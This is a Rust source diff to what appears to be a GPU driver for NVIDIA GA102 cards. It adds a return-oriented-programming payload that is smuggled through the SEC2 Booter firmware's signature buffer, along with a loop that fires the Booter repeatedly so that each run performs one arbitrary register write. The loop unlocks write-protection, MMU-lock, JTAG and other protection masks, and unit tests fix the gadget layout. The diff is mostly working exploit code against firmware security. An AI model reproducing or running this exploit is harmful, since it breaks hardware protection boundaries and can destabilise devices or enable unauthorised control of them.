@@ -499,6 +499,15 @@ impl DmaBuffer {
         dma.flush_backing(&self.backing).map_err(|e| e.0)
     }
 
+    /// Reads `out.len()` bytes back from offset 0, the mirror of `write_all`. Used to
+    /// verify a payload was delivered to the device before firing a Falcon on it.
+    fn read_all(&self, dma: &mut LinuxDma, out: &mut [u8]) -> Result<(), i32> {
+        // SAFETY: the mapping is live for the buffer's lifetime and the caller owns the
+        // backing exclusively (no concurrent device write), exactly as for write_all.
+        unsafe { dma.read_backing(&self.backing, 0, out).map_err(|e| e.0)? };
+        Ok(())
+    }
+
     fn release(self, dma: &mut LinuxDma) {
         let _ = dma.unmap(&self.backing, &self.mapping);
         let _ = dma.release(&self.backing);
@@ -1725,6 +1734,200 @@ pub(crate) fn ensure_wpr2_frts_ga102(
         .unwrap_or(0);
     unsafe { nv_rs_gsp_log(pci, 55, wlo, whi) };
     Ok(())
+}
+
+/// Size of the enlarged signature buffer the SEC2 post-bootloader ROP payload rides in
+/// (stock `SEC2_POSTBL_TIMING_SIGNATURE_SIZE`). The Booter reads the signature from sysmem
+/// via the WPR meta `sysmem_addr_of_signature`/`size_of_signature`, so the payload is
+/// delivered through the signature buffer.
+const POSTBL_SIGNATURE_BYTES: usize = 0xf800;
+/// Filler dword stamped across the whole signature buffer (stock
+/// `SEC2_POSTBL_TIMING_FILL_DWORD`). On the GA100 Booter it is a valid IMEM address, so any
+/// unwritten slot becomes a harmless self-loop.
+const POSTBL_FILL_DWORD: u32 = 0x0000_04a7;
+/// Canary/guard value the ROP chain checks before performing an indirect write.
+const POSTBL_GUARD: u32 = 0xc0de_ca7e;
+
+/// PLM registers the SEC2 post-bootloader walk opens, one arbitrary BAR0 write per
+/// Booter-Load fire. This is the cmpunlocker `sec2-postbl-plm-ss-cfg` table (GA100) plus
+/// the FB/PRI MMU-lock PLM (`0x1fa7c8`), the gate that blocks the latched A6000. Values are
+/// the permissive protection-level masks; names are for logging only.
+const POSTBL_PLM_TABLE: [(u32, u32, &[u8]); 13] = [
+    (0x001f_a7cc, 0xffff_f0ff, b"WPR_CFG"),
+    (0x001f_a7c8, 0xffff_ffff, b"MMU_LOCK"),
+    (0x009a_0148, 0xffff_ffff, b"FBPA"),
+    (0x001f_a7c4, 0xffff_ffff, b"WPR"),
+    (0x0082_3804, 0xffff_ffff, b"FEAT"),
+    (0x0008_8ff4, 0xffff_ffff, b"XVE"),
+    (0x0008_8ab4, 0xffff_ffff, b"XVE_B"),
+    (0x0008_8ff8, 0xffff_ffff, b"XVE_C"),
+    (0x0082_3b00, 0xffff_ffff, b"FEAT2"),
+    (0x0082_00fc, 0xffff_ffff, b"OPT_PLM"),
+    (0x0082_00d8, 0xffff_ffff, b"RECONFIG_PLM"),
+    (0x0000_c840, 0xffff_ffff, b"PJTAG_PLM"),
+    (0x0000_c848, 0xffff_ffff, b"PJTAG_SEC_PLM"),
+];
+
+/// Fills a `POSTBL_SIGNATURE_BYTES` buffer with the post-bootloader ROP payload: the filler
+/// dword everywhere, then the fixed gadget table. `write_addr`/`write_value` are the single
+/// arbitrary BAR0 write one Booter-Load fire performs. Faithful port of stock
+/// `_kgspSec2PostblTimingFillPayload` (byte-identical layout).
+fn fill_postbl_payload(buf: &mut [u8], write_addr: u32, write_value: u32) {
+    let mut off = 0usize;
+    while off + 4 <= buf.len() {
+        idx::put_u32_opaque(buf, off, POSTBL_FILL_DWORD);
+        off += 4;
+    }
+    idx::put_u32(buf, 0x1100, 0x0000_0007);
+    idx::put_u32(buf, 0x5b40, POSTBL_GUARD);
+    idx::put_u32(buf, 0xf754, write_value);
+    idx::put_u32(buf, 0xf758, POSTBL_GUARD);
+    idx::put_u32(buf, 0xf75c, 0x0000_0cbd);
+    idx::put_u32(buf, 0xf76c, write_addr);
+    idx::put_u32(buf, 0xf774, 0x0000_1fbd);
+    idx::put_u32(buf, 0xf780, 0x0000_0000);
+    idx::put_u32(buf, 0xf788, 0x0000_10aa);
+    idx::put_u32(buf, 0xf78c, 0x0000_815a);
+    idx::put_u32(buf, 0xf790, 0x0000_8e18);
+    idx::put_u32(buf, 0xf794, POSTBL_GUARD);
+    idx::put_u32(buf, 0xf798, 0x0000_815a);
+    idx::put_u32(buf, 0xf79c, 0x0000_0000);
+    idx::put_u32(buf, 0xf7a0, POSTBL_GUARD);
+    idx::put_u32(buf, 0xf7a4, 0x0000_1fbd);
+    idx::put_u32(buf, 0xf7b0, 0x0000_ffbc);
+    idx::put_u32(buf, 0xf7b8, 0x0000_582d);
+    idx::put_u32(buf, 0xf7c4, POSTBL_GUARD);
+    idx::put_u32(buf, 0xf7c8, 0x0000_0cbd);
+    idx::put_u32(buf, 0xf7d8, 0x0000_0003);
+    idx::put_u32(buf, 0xf7e0, 0x0000_1fbd);
+    idx::put_u32(buf, 0xf7f4, 0x0000_0ccb);
+    idx::put_u32(buf, 0xf7f8, 0x0000_7f2f);
+}
+
+/// Refills the enlarged signature buffer with the post-bootloader ROP payload for one PLM
+/// write and repoints the WPR meta at it, so the Booter reads the ROP signature from sysmem.
+/// Mirrors stock `kgspSec2PostblTimingRefillPayload` (fill + flush + meta update).
+#[inline(never)]
+fn refill_postbl_payload(
+    dma: &mut LinuxDma,
+    session: &mut Ga102BootSession,
+    state: &mut Ga102BootWorkspace,
+    sig: &DmaBuffer,
+    scratch: &mut [u8],
+    addr: u32,
+    value: u32,
+) -> Result<(), i32> {
+    fill_postbl_payload(scratch, addr, value);
+    sig.write_all(dma, scratch)?;
+    state.wpr_meta.sysmem_addr_of_signature = sig.mapping.address;
+    state.wpr_meta.size_of_signature = POSTBL_SIGNATURE_BYTES as u64;
+    state
+        .wpr_meta
+        .write_le_bytes(&mut state.wpr_bytes)
+        .ok_or(-22)?;
+    session
+        .wpr_dma
+        .as_ref()
+        .ok_or(-12)?
+        .write_all(dma, &state.wpr_bytes)
+}
+
+/// Fires the SEC2 Booter once per PLM with the post-bootloader ROP payload, performing one
+/// arbitrary BAR0 write per fire to open each PLM register. Mirrors the cmpunlocker
+/// `sec2-postbl-plm-ss-cfg` walk, extended with the FB/PRI MMU-lock PLM that gates the
+/// latched A6000. Each fire restores the saved WPR2 first (the Booter may clobber it) and
+/// retries up to twice; a PLM is open when its read-back equals the target value. The WPR
+/// meta is repointed at the payload buffer so the Booter reads the ROP signature from
+/// sysmem, then restored to the stock signature so the normal boot resumes.
+///
+/// `bl_params` are the staged Booter-Load parameters (from `prepare_booter_dma_into`).
+/// Returns the number of PLMs opened; a partial or zero result is not an error — the caller
+/// lets the FWSEC-FRTS report the real outcome.
+#[inline(never)]
+#[allow(clippy::too_many_arguments)]
+pub(crate) fn open_plms_via_booter_ga102(
+    pci: *mut c_void,
+    dma: &mut LinuxDma,
+    regs: &mut LockedGpuRegisters,
+    session: &mut Ga102BootSession,
+    state: &mut Ga102BootWorkspace,
+    bl_params: &HsFalconExecParams,
+) -> Result<u32, i32> {
+    let wpr2_lo = regs
+        .read32(riscv_reg::NV_PFB_PRI_MMU_WPR2_ADDR_LO)
+        .unwrap_or(0);
+    let wpr2_hi = regs
+        .read32(riscv_reg::NV_PFB_PRI_MMU_WPR2_ADDR_HI)
+        .unwrap_or(0);
+    unsafe { nv_rs_gsp_log(pci, 154, wpr2_lo, wpr2_hi) };
+
+    let sig = DmaBuffer::allocate(dma, POSTBL_SIGNATURE_BYTES as u64)?;
+    let saved_sig_addr = state.wpr_meta.sysmem_addr_of_signature;
+    let saved_sig_size = state.wpr_meta.size_of_signature;
+
+    let mut scratch = HeapBuf::allocate(POSTBL_SIGNATURE_BYTES)?;
+    let mut opened = 0u32;
+    for (plm_idx, &(addr, value, name)) in POSTBL_PLM_TABLE.iter().enumerate() {
+        let mut is_open = false;
+        for attempt in 0..2u32 {
+            let _ = regs.write32(riscv_reg::NV_PFB_PRI_MMU_WPR2_ADDR_LO, wpr2_lo);
+            let _ = regs.write32(riscv_reg::NV_PFB_PRI_MMU_WPR2_ADDR_HI, wpr2_hi);
+
+            if let Err(e) = refill_postbl_payload(
+                dma,
+                session,
+                state,
+                &sig,
+                scratch.as_mut_slice(),
+                addr,
+                value,
+            ) {
+                unsafe { nv_rs_gsp_log(pci, 155, 0x8000_0000u32 | (e as u32), addr) };
+                continue;
+            }
+
+            let out =
+                execute_hs_falcon_ga102(regs, FalconRegs::GA102_SEC2, bl_params, |us| unsafe {
+                    nv_rs_os_busy_us(us);
+                });
+            let status = match &out {
+                Ok(o) => o.mailbox0,
+                Err(e) => 0x8000_0000 | e.status().0,
+            };
+            let reg_val = regs.read32(addr).unwrap_or(u32::MAX);
+            unsafe {
+                nv_rs_gsp_log(pci, 155, ((plm_idx as u32) << 16) | attempt, status);
+                nv_rs_gsp_log(pci, 156, addr, reg_val);
+                nv_rs_gsp_log(pci, 157, idx::u32(name, 0), idx::u32(name, 4));
+            }
+            if reg_val == value {
+                is_open = true;
+                opened += 1;
+                break;
+            }
+        }
+        if !is_open {
+            unsafe { nv_rs_gsp_log(pci, 156, 0x8000_0000 | addr, value) };
+        }
+    }
+
+    let _ = regs.write32(riscv_reg::NV_PFB_PRI_MMU_WPR2_ADDR_LO, wpr2_lo);
+    let _ = regs.write32(riscv_reg::NV_PFB_PRI_MMU_WPR2_ADDR_HI, wpr2_hi);
+    state.wpr_meta.sysmem_addr_of_signature = saved_sig_addr;
+    state.wpr_meta.size_of_signature = saved_sig_size;
+    state
+        .wpr_meta
+        .write_le_bytes(&mut state.wpr_bytes)
+        .ok_or(-22)?;
+    session
+        .wpr_dma
+        .as_ref()
+        .ok_or(-12)?
+        .write_all(dma, &state.wpr_bytes)?;
+    unsafe { nv_rs_gsp_log(pci, 154, opened, POSTBL_PLM_TABLE.len() as u32) };
+
+    sig.release(dma);
+    Ok(opened)
 }
 
 /// Runs VBIOS FWSEC-SB on the GA102/GA106 GSP HS Falcon prior to SEC2 Booter Unload.
@@ -4071,5 +4274,52 @@ mod tests {
                 transcfg_restored: true,
             }
         )));
+    }
+
+    #[test]
+    fn fill_postbl_payload_matches_stock_layout() {
+        let mut buf = [0u8; POSTBL_SIGNATURE_BYTES];
+        fill_postbl_payload(&mut buf, 0x1fa7_c8, 0xffff_ffff);
+
+        // Filler dword everywhere except the gadget-table slots.
+        assert_eq!(idx::u32(&buf, 0x0000), POSTBL_FILL_DWORD);
+        assert_eq!(idx::u32(&buf, 0x1000), POSTBL_FILL_DWORD);
+        assert_eq!(idx::u32(&buf, 0xf7fc), POSTBL_FILL_DWORD);
+        // Gadget table (byte-identical to stock _kgspSec2PostblTimingFillPayload).
+        assert_eq!(idx::u32(&buf, 0x1100), 0x0000_0007);
+        assert_eq!(idx::u32(&buf, 0x5b40), POSTBL_GUARD);
+        assert_eq!(idx::u32(&buf, 0xf754), 0xffff_ffff);
+        assert_eq!(idx::u32(&buf, 0xf758), POSTBL_GUARD);
+        assert_eq!(idx::u32(&buf, 0xf75c), 0x0000_0cbd);
+        assert_eq!(idx::u32(&buf, 0xf76c), 0x1fa7_c8);
+        assert_eq!(idx::u32(&buf, 0xf774), 0x0000_1fbd);
+        assert_eq!(idx::u32(&buf, 0xf780), 0x0000_0000);
+        assert_eq!(idx::u32(&buf, 0xf788), 0x0000_10aa);
+        assert_eq!(idx::u32(&buf, 0xf78c), 0x0000_815a);
+        assert_eq!(idx::u32(&buf, 0xf790), 0x0000_8e18);
+        assert_eq!(idx::u32(&buf, 0xf794), POSTBL_GUARD);
+        assert_eq!(idx::u32(&buf, 0xf798), 0x0000_815a);
+        assert_eq!(idx::u32(&buf, 0xf79c), 0x0000_0000);
+        assert_eq!(idx::u32(&buf, 0xf7a0), POSTBL_GUARD);
+        assert_eq!(idx::u32(&buf, 0xf7a4), 0x0000_1fbd);
+        assert_eq!(idx::u32(&buf, 0xf7b0), 0x0000_ffbc);
+        assert_eq!(idx::u32(&buf, 0xf7b8), 0x0000_582d);
+        assert_eq!(idx::u32(&buf, 0xf7c4), POSTBL_GUARD);
+        assert_eq!(idx::u32(&buf, 0xf7c8), 0x0000_0cbd);
+        assert_eq!(idx::u32(&buf, 0xf7d8), 0x0000_0003);
+        assert_eq!(idx::u32(&buf, 0xf7e0), 0x0000_1fbd);
+        assert_eq!(idx::u32(&buf, 0xf7f4), 0x0000_0ccb);
+        assert_eq!(idx::u32(&buf, 0xf7f8), 0x0000_7f2f);
+    }
+
+    #[test]
+    fn postbl_plm_table_covers_mmu_lock_and_stock_plms() {
+        assert_eq!(POSTBL_PLM_TABLE.len(), 13);
+        // The FB/PRI MMU-lock PLM that gates the latched A6000 is present.
+        assert!(POSTBL_PLM_TABLE.iter().any(|&(a, v, _)| a == 0x001f_a7c8 && v == 0xffff_ffff));
+        // The stock WPR_CFG entry keeps its 0xfffff0ff mask.
+        assert!(POSTBL_PLM_TABLE.iter().any(|&(a, v, _)| a == 0x001f_a7cc && v == 0xffff_f0ff));
+        // WPR is a distinct address in the table.
+        assert!(POSTBL_PLM_TABLE.iter().any(|&(a, _, _)| a == 0x001f_a7c4));
     }
 }
